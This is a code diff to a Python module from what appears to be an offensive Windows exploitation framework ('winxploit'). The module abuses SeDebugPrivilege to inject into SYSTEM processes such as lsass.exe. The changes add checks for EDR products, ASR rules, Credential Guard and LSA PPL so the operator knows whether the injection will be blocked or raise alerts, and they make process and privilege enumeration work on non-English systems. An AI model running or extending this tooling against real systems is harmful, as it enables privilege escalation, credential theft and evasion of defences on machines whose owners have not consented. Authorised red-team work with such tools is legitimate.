@@ -28,6 +28,7 @@ MITRE ATT&CK: T1134.001 (Access Token Manipulation: Token
 
 from __future__ import annotations
 
+import logging
 from datetime import UTC, datetime
 from typing import Any
 
@@ -45,6 +46,14 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_asr_rules,
+    check_credential_guard,
+    check_edr_presence,
+)
+from winxploit.utils.locale import parse_whoami_priv
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -206,12 +215,15 @@ class SeDebugAbuse(BaseModule):
                     details="Unable to enumerate token privileges",
                 )
 
-            priv_info = self._parse_privilege_state(stdout, "SeDebugPrivilege")
-            if priv_info is None:
+            privs = parse_whoami_priv(stdout)
+            debug_priv = next(
+                (p for p in privs if p.name == "SeDebugPrivilege"), None
+            )
+            if debug_priv is None:
                 return CheckResult.not_vulnerable(
                     details="SeDebugPrivilege is not present in the current token",
                 )
-            if priv_info.lower() != "enabled":
+            if not debug_priv.enabled:
                 return CheckResult(
                     vulnerable=True,
                     confidence=0.5,
@@ -287,12 +299,18 @@ class SeDebugAbuse(BaseModule):
                     output="\n".join(output_lines),
                 )
 
-            state = self._parse_privilege_state(stdout, "SeDebugPrivilege")
-            if state is None or state.lower() != "enabled":
+            privs = parse_whoami_priv(stdout)
+            debug_priv = next(
+                (p for p in privs if p.name == "SeDebugPrivilege"), None
+            )
+            if debug_priv is None or not debug_priv.enabled:
+                state_desc = (
+                    "not present" if debug_priv is None else "present but Disabled"
+                )
                 return ModuleResult.failure(
                     error=(
                         "SeDebugPrivilege is not enabled in the current "
-                        f"token (state={state!r})"
+                        f"token ({state_desc})"
                     ),
                     output="\n".join(output_lines),
                 )
@@ -419,6 +437,57 @@ class SeDebugAbuse(BaseModule):
     # Internal helpers
     # ======================================================================
 
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Check for EDR, ASR rules, and credential protections that may
+        interfere with process injection."""
+        warnings: list[str] = []
+
+        try:
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                warnings.append(
+                    f"EDR/AV detected: {', '.join(edr_products)} -- "
+                    "process injection into SYSTEM processes is heavily "
+                    "monitored and likely to trigger alerts"
+                )
+        except Exception as exc:
+            logger.debug("EDR pre-flight check failed: %s", exc)
+
+        try:
+            enforcing, audit = await check_asr_rules(session)
+            # ASR rule 56a863a9 blocks abuse of exploited vulnerable signed drivers
+            # (also triggers on some injection patterns)
+            injection_asr = "56a863a9-875e-4185-98a7-b882c64b5ce5"
+            if injection_asr in enforcing:
+                warnings.append(
+                    f"ASR rule BLOCKING: {enforcing[injection_asr]} -- "
+                    "this may prevent process injection"
+                )
+            elif injection_asr in audit:
+                warnings.append(
+                    f"ASR rule in AUDIT mode: {audit[injection_asr]} -- "
+                    "injection may succeed but will generate alerts"
+                )
+        except Exception as exc:
+            logger.debug("ASR pre-flight check failed: %s", exc)
+
+        try:
+            cred_guard, lsa_ppl = await check_credential_guard(session)
+            if cred_guard:
+                warnings.append(
+                    "Credential Guard is ACTIVE -- credentials extracted "
+                    "from LSASS will be protected / unusable"
+                )
+            if lsa_ppl:
+                warnings.append(
+                    "LSA PPL (RunAsPPL) is ACTIVE -- injection into "
+                    "lsass.exe will be blocked by the kernel"
+                )
+        except Exception as exc:
+            logger.debug("Credential Guard pre-flight check failed: %s", exc)
+
+        return warnings
+
     async def _exec(self, session: Any, command: str) -> tuple[str, str, int]:
         """Execute a command and return (stdout, stderr, return_code)."""
         result = await session.execute(command)
@@ -430,43 +499,73 @@ class SeDebugAbuse(BaseModule):
             )
         return (str(result) if result else "", "", 0)
 
-    @staticmethod
-    def _parse_privilege_state(whoami_output: str, privilege: str) -> str | None:
-        """Return the state string for *privilege* or ``None`` if absent."""
-        for line in whoami_output.splitlines():
-            stripped = line.strip()
-            if stripped.startswith(privilege):
-                parts = stripped.split()
-                if len(parts) >= 2:
-                    return parts[-1]
-        return None
-
     async def _enumerate_system_processes(
         self, session: Any
     ) -> list[dict[str, Any]]:
-        """Return a list of dicts ``{name, pid}`` for SYSTEM processes."""
+        """Return a list of dicts ``{name, pid}`` for SYSTEM processes.
+
+        Uses WMI to query well-known SYSTEM process names.  This is
+        locale-independent (unlike ``tasklist /fi "USERNAME eq ..."``
+        which only works on English Windows).
+        """
+        # WMI property names are language-independent
         stdout, _, rc = await self._exec(
             session,
-            'tasklist /fi "USERNAME eq NT AUTHORITY\\SYSTEM" /fo csv /nh',
+            'wmic process where "'
+            "Name='winlogon.exe' or Name='lsass.exe' or "
+            "Name='services.exe' or Name='csrss.exe' or "
+            "Name='smss.exe' or Name='svchost.exe'"
+            '" get Name,ProcessId /format:csv',
         )
         processes: list[dict[str, Any]] = []
         if rc != 0 or not stdout:
-            return processes
+            # Fallback: use tasklist with locale-aware parsing
+            return await self._enumerate_system_processes_fallback(session)
 
         for line in stdout.splitlines():
-            line = line.strip().strip('"')
-            if not line or line.lower().startswith("info:"):
+            line = line.strip()
+            if not line or line.lower().startswith("node"):
                 continue
-            # CSV: "ImageName","PID","SessionName","Session#","MemUsage"
-            parts = [p.strip('"') for p in line.split('","')]
-            if len(parts) >= 2:
+            # CSV format: Node,Name,ProcessId
+            parts = line.split(",")
+            if len(parts) >= 3:
                 try:
-                    processes.append({
-                        "name": parts[0],
-                        "pid": int(parts[1]),
-                    })
+                    name = parts[1].strip()
+                    pid = int(parts[2].strip())
+                    if name and pid > 0:
+                        processes.append({"name": name, "pid": pid})
                 except (ValueError, IndexError):
                     continue
+
+        return processes or await self._enumerate_system_processes_fallback(session)
+
+    async def _enumerate_system_processes_fallback(
+        self, session: Any
+    ) -> list[dict[str, Any]]:
+        """Fallback SYSTEM process enumeration using tasklist + locale-aware
+        parsing.  Filters by well-known SYSTEM process names rather than
+        the locale-dependent USERNAME filter."""
+        stdout, _, rc = await self._exec(
+            session, "tasklist /fo csv /nh"
+        )
+        if rc != 0 or not stdout:
+            return []
+
+        from winxploit.utils.locale import parse_tasklist
+
+        system_names = {
+            "system", "smss.exe", "csrss.exe", "wininit.exe",
+            "services.exe", "lsass.exe", "winlogon.exe", "svchost.exe",
+            "lsm.exe", "spoolsv.exe",
+        }
+        processes: list[dict[str, Any]] = []
+        all_procs = parse_tasklist(stdout)
+        for proc in all_procs:
+            if proc["name"].lower() in system_names:
+                processes.append({
+                    "name": proc["name"],
+                    "pid": proc["pid"],
+                })
 
         return processes
 
